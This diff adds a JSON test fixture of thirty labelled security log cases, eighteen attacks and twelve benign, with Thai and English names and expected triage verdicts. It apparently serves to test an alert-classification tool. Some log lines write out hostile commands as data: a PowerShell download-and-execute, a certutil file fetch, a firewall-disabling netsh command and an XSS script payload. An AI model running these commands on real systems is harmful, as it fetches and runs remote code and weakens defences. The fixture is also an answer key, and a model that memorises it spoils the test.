@@ -1,0 +1,522 @@
+{
+  "version": 1,
+  "cases": [
+    {
+      "id": "blind-01",
+      "kind": "attack",
+      "name": {
+        "th": "SSH ถูกเดารหัสจนเข้าได้",
+        "en": "SSH guessed until it worked"
+      },
+      "log": [
+        "Dec 23 04:01:00 bastion sshd[210]: Failed password for deploy from 203.0.113.21 port 5511 ssh2",
+        "Dec 23 04:01:01 bastion sshd[210]: Failed password for deploy from 203.0.113.21 port 5511 ssh2",
+        "Dec 23 04:01:02 bastion sshd[210]: Failed password for deploy from 203.0.113.21 port 5511 ssh2",
+        "Dec 23 04:01:03 bastion sshd[210]: Failed password for deploy from 203.0.113.21 port 5511 ssh2",
+        "Dec 23 04:01:04 bastion sshd[210]: Failed password for deploy from 203.0.113.21 port 5511 ssh2",
+        "Dec 23 04:01:09 bastion sshd[210]: Accepted password for deploy from 203.0.113.21 port 5530 ssh2"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "account-compromise",
+          "brute-force"
+        ]
+      }
+    },
+    {
+      "id": "blind-02",
+      "kind": "attack",
+      "name": {
+        "th": "ลองรหัสกับอีเมลหลายคน",
+        "en": "Mail accounts sprayed"
+      },
+      "log": [
+        "2026-12-23 04:10:00 MAIL01 authentication failure account=staff0 client_ip=198.51.100.33",
+        "2026-12-23 04:10:01 MAIL01 authentication failure account=staff1 client_ip=198.51.100.33",
+        "2026-12-23 04:10:02 MAIL01 authentication failure account=staff2 client_ip=198.51.100.33",
+        "2026-12-23 04:10:03 MAIL01 authentication failure account=staff3 client_ip=198.51.100.33",
+        "2026-12-23 04:10:04 MAIL01 authentication failure account=staff4 client_ip=198.51.100.33",
+        "2026-12-23 04:10:05 MAIL01 authentication failure account=staff5 client_ip=198.51.100.33",
+        "2026-12-23 04:10:06 MAIL01 authentication failure account=staff6 client_ip=198.51.100.33"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "password-spray"
+        ]
+      }
+    },
+    {
+      "id": "blind-03",
+      "kind": "attack",
+      "name": {
+        "th": "มัลแวร์ที่ EDR ลบแล้ว",
+        "en": "Malware removed by EDR"
+      },
+      "log": [
+        "2026-12-23 04:20:00 LAP-22 EDR threat=Trojan.Generic file=setup.exe result=removed"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "malware"
+        ]
+      }
+    },
+    {
+      "id": "blind-04",
+      "kind": "attack",
+      "name": {
+        "th": "ไฟล์ถูกเปลี่ยนนามสกุลจำนวนมาก",
+        "en": "Mass file renaming"
+      },
+      "log": [
+        "2026-12-23 04:25:00 FILE03 4,812 files renamed to .locked in 90 seconds by user=user31",
+        "2026-12-23 04:26:00 FILE03 README_RESTORE.txt created in 220 folders"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "ransomware"
+        ]
+      }
+    },
+    {
+      "id": "blind-05",
+      "kind": "attack",
+      "name": {
+        "th": "Kerberoasting",
+        "en": "Kerberoasting"
+      },
+      "log": [
+        "2026-12-23 04:30:00 DC01 EventID=4769 user=user40 requested 61 service tickets encryption=0x17 within 1 minute"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "kerberoasting"
+        ]
+      }
+    },
+    {
+      "id": "blind-06",
+      "kind": "attack",
+      "name": {
+        "th": "อีเมลผู้บริหารปลอมให้โอนเงิน",
+        "en": "Fake executive payment request"
+      },
+      "log": [
+        "Email claiming to be the CEO asks finance to change a supplier bank account and pay today",
+        "sender domain registered yesterday: examp1e.example.com"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "blind-07",
+      "kind": "attack",
+      "name": {
+        "th": "ขุดเหรียญบนเซิร์ฟเวอร์",
+        "en": "Cryptomining on a server"
+      },
+      "log": [
+        "2026-12-23 04:40:00 WEB02 process=xmrig cpu=98% connection to pool.example.net:3333"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "cryptomining"
+        ]
+      }
+    },
+    {
+      "id": "blind-08",
+      "kind": "attack",
+      "name": {
+        "th": "สร้างกฎส่งต่ออีเมลออกนอก",
+        "en": "Outside mail forwarding rule"
+      },
+      "log": [
+        "2026-12-23 04:45:00 M365 New-InboxRule user=user41 ForwardTo=box@example.org DeleteMessage=True"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "mail-forwarding"
+        ]
+      }
+    },
+    {
+      "id": "blind-09",
+      "kind": "attack",
+      "name": {
+        "th": "XSS ในช่องค้นหา",
+        "en": "Cross-site scripting"
+      },
+      "log": [
+        "198.51.100.35 - - [23/Dec/2026:04:50:00 +0700] \"GET /s?q=<script>alert(1)</script> HTTP/1.1\" 200 900"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "web-exploit"
+        ]
+      }
+    },
+    {
+      "id": "blind-10",
+      "kind": "attack",
+      "name": {
+        "th": "PowerShell ดาวน์โหลดไฟล์",
+        "en": "PowerShell download"
+      },
+      "log": [
+        "2026-12-23 04:55:00 LAP-23 parent=winword.exe process=powershell.exe args=\"IEX (New-Object Net.WebClient).DownloadString('http://files.example.net/a')\""
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "powershell"
+        ]
+      }
+    },
+    {
+      "id": "blind-11",
+      "kind": "attack",
+      "name": {
+        "th": "ใช้ certutil ดึงไฟล์",
+        "en": "certutil used to fetch a file"
+      },
+      "log": [
+        "2026-12-23 05:00:00 SRV09 cmd=\"certutil -urlcache -split -f http://files.example.net/b.exe b.exe\""
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "living-off-the-land"
+        ]
+      }
+    },
+    {
+      "id": "blind-12",
+      "kind": "attack",
+      "name": {
+        "th": "ดัมพ์ LSASS ด้วย Task Manager",
+        "en": "LSASS dump file"
+      },
+      "log": [
+        "2026-12-23 05:05:00 SRV10 file created C:\\Users\\ops\\lsass.DMP process=taskmgr.exe"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "credential-dump"
+        ]
+      }
+    },
+    {
+      "id": "blind-13",
+      "kind": "attack",
+      "name": {
+        "th": "ส่งไฟล์ลูกค้าไปคลาวด์ส่วนตัว",
+        "en": "Files sent to personal cloud"
+      },
+      "log": [
+        "2026-12-23 05:10:00 DLP01 user=user42 uploaded customer_list.xlsx (210 MB) to personal cloud storage"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "exfiltration"
+        ]
+      }
+    },
+    {
+      "id": "blind-14",
+      "kind": "attack",
+      "name": {
+        "th": "สแกนหลายพอร์ตที่ถูกบล็อก",
+        "en": "Blocked sweep over many ports"
+      },
+      "log": [
+        "2026-12-23 05:15:00 FW01 deny src=198.51.100.36 dst=192.0.2.10 dport=21",
+        "2026-12-23 05:15:01 FW01 deny src=198.51.100.36 dst=192.0.2.10 dport=22",
+        "2026-12-23 05:15:02 FW01 deny src=198.51.100.36 dst=192.0.2.10 dport=23",
+        "2026-12-23 05:15:03 FW01 deny src=198.51.100.36 dst=192.0.2.10 dport=25",
+        "2026-12-23 05:15:04 FW01 deny src=198.51.100.36 dst=192.0.2.10 dport=80",
+        "2026-12-23 05:15:05 FW01 deny src=198.51.100.36 dst=192.0.2.10 dport=443",
+        "2026-12-23 05:15:06 FW01 deny src=198.51.100.36 dst=192.0.2.10 dport=3389",
+        "2026-12-23 05:15:07 FW01 deny src=198.51.100.36 dst=192.0.2.10 dport=8080"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "port-scan"
+        ]
+      }
+    },
+    {
+      "id": "blind-15",
+      "kind": "attack",
+      "name": {
+        "th": "ปิดไฟร์วอลล์ของเครื่อง",
+        "en": "Host firewall turned off"
+      },
+      "log": [
+        "2026-12-23 05:20:00 SRV11 cmd=\"netsh advfirewall set allprofiles state off\" user=user43"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "defense-disabled"
+        ]
+      }
+    },
+    {
+      "id": "blind-16",
+      "kind": "attack",
+      "name": {
+        "th": "แจ้งเตือนไทย: ถูกยึดบัญชี",
+        "en": "Thai alert: account taken over"
+      },
+      "log": [
+        "ผู้ใช้แจ้งว่ามีคนเข้าอีเมลของตนจากต่างประเทศและส่งเมลหาลูกค้า โดยเจ้าตัวไม่ได้ทำ"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "account-compromise"
+        ]
+      }
+    },
+    {
+      "id": "blind-17",
+      "kind": "attack",
+      "name": {
+        "th": "โทรศัพท์หลอกขอรหัส OTP",
+        "en": "Phone scam for an OTP"
+      },
+      "log": [
+        "Caller posing as IT asked the user for the OTP and the user read it out"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "scenarios": [
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "blind-18",
+      "kind": "attack",
+      "name": {
+        "th": "คำขอ DNS ยาวผิดปกติ",
+        "en": "Long random DNS names"
+      },
+      "log": [
+        "2026-12-23 05:30:00 DNS01 query aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.t.example.net type=TXT client=10.1.4.9",
+        "2026-12-23 05:30:01 DNS01 query bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb.t.example.net type=TXT client=10.1.4.9",
+        "2026-12-23 05:30:02 DNS01 query cccccccccccccccccccccccccccccccccccccccc.t.example.net type=TXT client=10.1.4.9",
+        "2026-12-23 05:30:03 DNS01 query dddddddddddddddddddddddddddddddddddddddd.t.example.net type=TXT client=10.1.4.9"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": [
+          "dns-tunnel"
+        ]
+      }
+    },
+    {
+      "id": "blind-19",
+      "kind": "normal",
+      "name": {
+        "th": "ผู้ใช้พิมพ์รหัสผิดสองครั้ง",
+        "en": "User mistyped twice"
+      },
+      "log": [
+        "2026-12-23 06:00:00 VPN01 login failed user=user50 src=192.0.2.50",
+        "2026-12-23 06:00:20 VPN01 login failed user=user50 src=192.0.2.50",
+        "2026-12-23 06:00:40 VPN01 login success user=user50 src=192.0.2.50"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-20",
+      "kind": "normal",
+      "name": {
+        "th": "ติดตั้งแพตช์ประจำเดือน",
+        "en": "Monthly patching"
+      },
+      "log": [
+        "2026-12-23 06:05:00 WSUS01 installed 14 updates on 220 computers, 0 failed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-21",
+      "kind": "normal",
+      "name": {
+        "th": "สแกนไวรัสไม่พบอะไร",
+        "en": "Clean virus scan"
+      },
+      "log": [
+        "2026-12-23 06:10:00 LAP-30 full scan completed threats=0"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-22",
+      "kind": "normal",
+      "name": {
+        "th": "อบรมเรื่องฟิชชิง",
+        "en": "Phishing awareness course"
+      },
+      "log": [
+        "HR reminder: the phishing awareness course is due on Friday"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-23",
+      "kind": "normal",
+      "name": {
+        "th": "ผู้ดูแลเพิ่มพนักงานใหม่ตามใบขอ",
+        "en": "New starter account with a ticket"
+      },
+      "log": [
+        "2026-12-23 06:15:00 DC01 EventID=4720 user=user51 created by helpdesk1, approved change CHG-1001"
+      ],
+      "expect": {
+        "verdict": "BTP",
+        "scenarios": [
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "blind-24",
+      "kind": "normal",
+      "name": {
+        "th": "สำรองข้อมูลไปคลาวด์บริษัท",
+        "en": "Company cloud backup"
+      },
+      "log": [
+        "2026-12-23 06:20:00 BKP01 nightly backup copied 800 GB to company storage, job success"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-25",
+      "kind": "normal",
+      "name": {
+        "th": "คู่มือเขียนถึงแรนซัมแวร์",
+        "en": "Policy document about ransomware"
+      },
+      "log": [
+        "Document updated: what to do if you see ransomware, version 3"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-26",
+      "kind": "normal",
+      "name": {
+        "th": "ทดสอบโหลดเว็บตามแผน",
+        "en": "Planned load test"
+      },
+      "log": [
+        "Load test of the shop site tonight 22:00, approved change, traffic will look like an HTTP flood"
+      ],
+      "expect": {
+        "verdict": "BTP",
+        "scenarios": [
+          "ddos"
+        ]
+      }
+    },
+    {
+      "id": "blind-27",
+      "kind": "normal",
+      "name": {
+        "th": "เปิดเว็บปกติ",
+        "en": "Ordinary web visits"
+      },
+      "log": [
+        "192.0.2.60 - - [23/Dec/2026:06:30:00 +0700] \"GET /products?id=12 HTTP/1.1\" 200 4100",
+        "192.0.2.60 - - [23/Dec/2026:06:30:02 +0700] \"GET /missing.png HTTP/1.1\" 404 120"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-28",
+      "kind": "normal",
+      "name": {
+        "th": "PowerShell ของฝ่ายไอที",
+        "en": "Routine admin script"
+      },
+      "log": [
+        "2026-12-23 06:35:00 SRV12 process=powershell.exe args=-File C:\\Scripts\\inventory.ps1 user=svc-inventory"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-29",
+      "kind": "normal",
+      "name": {
+        "th": "ไฟร์วอลล์บล็อกทั่วไป",
+        "en": "Ordinary firewall deny"
+      },
+      "log": [
+        "2026-12-23 06:40:00 FW01 deny src=10.1.2.3 dst=192.0.2.99 dport=123"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "blind-30",
+      "kind": "normal",
+      "name": {
+        "th": "ล้างถังขยะ log เก่า",
+        "en": "Old log rotation"
+      },
+      "log": [
+        "2026-12-23 06:45:00 LOG01 rotated and compressed logs older than 90 days"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "scenarios": []
+      }
+    }
+  ]
+}
